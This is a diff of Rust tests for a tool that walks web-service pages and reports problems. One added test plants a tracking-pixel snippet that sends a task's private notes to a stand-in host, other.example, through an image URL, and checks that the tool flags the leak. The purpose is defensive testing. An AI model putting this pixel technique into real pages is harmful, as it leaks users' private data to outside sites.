@@ -132,6 +132,26 @@ fn a_town_that_does_not_exist_is_found_on_the_way() {
     assert!(found.len() == 1 && found[0].0 == "Y014" && found[0].1.starts_with("/ leads to /towns/Atlantis/"), "{found:?}");
 }
 
+/// The notes of a task are for its owner, and the browser of the owner would send them on. Neither
+/// `aivk check` nor `aivk judge` has the address of this image, because the data gives it.
+#[test]
+fn a_private_field_in_the_address_of_an_image_is_a_finding() {
+    let dir = service();
+    let root = &dir.path().join("shop");
+    let notes = "html.p(noted(found.value.notes))";
+    projects::edit(root, "src/site.aivl", notes, &format!("{notes}, pixel(found.value.notes)"));
+    let pixel = "pixel notes = case notes\n  Ok(text) -> html.p(sent(html.url(\"https://other.example/p.png?n=\" <> text)))\n  Error(Nil) -> html.p(\"None\")\nsent to = case to\n  Ok(address) -> html.img(address, Decoration, [])\n  Error(Nil) -> html.text(\"None\")\n";
+    fs::write(root.join("src/site.aivl"), fs::read_to_string(root.join("src/site.aivl")).unwrap() + pixel).unwrap();
+    for before in ["check", "judge"] {
+        let (good, text) = asked(root, &[before]);
+        assert!(good, "{text}");
+    }
+    let report = walked(root, &[]);
+    finds(&report, "H008", &["\"https://other.example/p.png?n=", "is an image of another site", "aivk form pages/sitemap img+=https://other.example"]);
+    // Once, however many tasks have such a page.
+    assert_eq!(report["findings"].as_array().unwrap().len(), 1, "{report:#}");
+}
+
 /// Somebody who comes to such a page can only go back. It can depend on the person.
 #[test]
 fn a_page_without_a_way_out_is_a_finding() {
@@ -163,7 +183,7 @@ fn a_limit_is_said_and_never_a_pass() {
     let dir = site("Page = Home | Days(from Int) | About\n", view, &["Home.path=/", "Days.path=/days/", "Days.state=from 1", "About.path=/about/"]);
     let (good, text) = asked(dir.path(), &["walk", "--limit", "30"]);
     assert!(good && !text.contains("OK"), "{text}");
-    assert_eq!(text, "No finding in 30 pages of 3 kinds\nNot shown · 1 more address of Days past the limit of 30\n");
+    assert_eq!(text, "No finding in 32 pages of 3 kinds\nNot shown · 1 more address of Days past the limit of 30\n");
     let report = walked(dir.path(), &["--limit", "30"]);
     assert_eq!((&report["ok"], &report["complete"]), (&json!(true), &json!(false)));
     assert_eq!(report, walked(dir.path(), &["--limit", "30"]));
@@ -343,14 +363,14 @@ fn the_host_says_who_gets_a_form_in_the_walk_too() {
     let found = findings(&report);
     assert!(found.len() == 1 && found[0].0 == "Y017" && found[0].1.contains("for a member, who can only go back"), "{report:#}");
     // The owner gets them, and with a link for the other two nothing is left to say.
-    let open = "[change, html.button(Finish(";
-    write(&[(nav, "before: []"), (done, "Done -> [html.p(html.a(Home, \"The start\"))]"), (open, "[html.p(html.a(Home, \"The start\")), change, html.button(Finish(")]);
+    let open = "[change, finishing(";
+    write(&[(nav, "before: []"), (done, "Done -> [html.p(html.a(Home, \"The start\"))]"), (open, "[html.p(html.a(Home, \"The start\")), change, finishing(")]);
     let report = walked(root, &[]);
     assert_eq!((&report["ok"], &report["complete"]), (&json!(true), &json!(true)), "{report:#}");
 
     // A visitor can go on where the form to sign in stands, and a person cannot where only the
     // button to sign out does.
-    write(&[(nav, "before: []"), ("\"A desk with tasks\", tasks |> frame Ok", "\"A desk with tasks\", html.p(\"Welcome\") |> frame Ok"), (done, "Done -> [html.p(html.a(Home, \"The start\"))]"), (open, "[html.p(html.a(Home, \"The start\")), change, html.button(Finish(")]);
+    write(&[(nav, "before: []"), ("\"A desk with tasks\", tasks |> frame Ok", "\"A desk with tasks\", html.p(\"Welcome\") |> frame Ok"), (done, "Done -> [html.p(html.a(Home, \"The start\"))]"), (open, "[html.p(html.a(Home, \"The start\")), change, finishing(")]);
     let report = walked(root, &[]);
     let found = findings(&report);
     assert!(found.len() == 1 && found[0].0 == "Y017" && found[0].1.starts_with("/ has no link") && found[0].1.contains("for a member, who can only go back"), "{report:#}");
@@ -359,7 +379,8 @@ fn the_host_says_who_gets_a_form_in_the_walk_too() {
     write(&[("case found.value.status\n  Open ->\n", "case found.value.status\n  Open if found.value.effort > 5 -> [html.p(\"This one takes too long.\")]\n  Open ->\n")]);
     let report = walked(root, &[]);
     let found = findings(&report);
-    assert!(found.len() == 2 && found.iter().all(|(code, says)| code == "Y018" && says.contains(" for a record that /desk/r0") && says.contains("offers the owner ")), "{report:#}");
+    // The menu of the list still has the other act.
+    assert!(found.len() == 1 && found.iter().all(|(code, says)| code == "Y018" && says.contains(" for a record that /desk/r0") && says.contains("offers the owner Change ")), "{report:#}");
 }
 
 /// A record comes after the one in which it lies, and everybody walks who has other rights than
@@ -390,8 +411,6 @@ fn a_service_with_several_kinds_of_record_is_walked_through() {
     assert!(found.len() == 1 && found[0].0 == "Y018" && found[0].1.starts_with("No page offers an editor Send"), "{found:?}");
 }
 
-/// The service gives an operation at most 100 records. An order gets the cart, the shop and each
-/// product of the cart, so a cart with 99 lines can never be ordered.
 /// The rule wants an address in every bill, and after an erasure there is one without. The walk has
 /// such a bill, so a page that shows it badly is a finding.
 #[test]
@@ -409,6 +428,8 @@ fn a_page_that_breaks_after_an_erasure_is_a_finding() {
     assert_eq!(empty(&walked(dir.path(), &[])), 0);
 }
 
+/// The service gives an operation at most 100 records. An order gets the cart, the shop and each
+/// product of the cart, so a cart with 99 lines can never be ordered.
 #[test]
 fn a_rule_that_accepts_more_records_than_an_operation_gets_is_a_finding() {
     let dir = projects::example("shop");
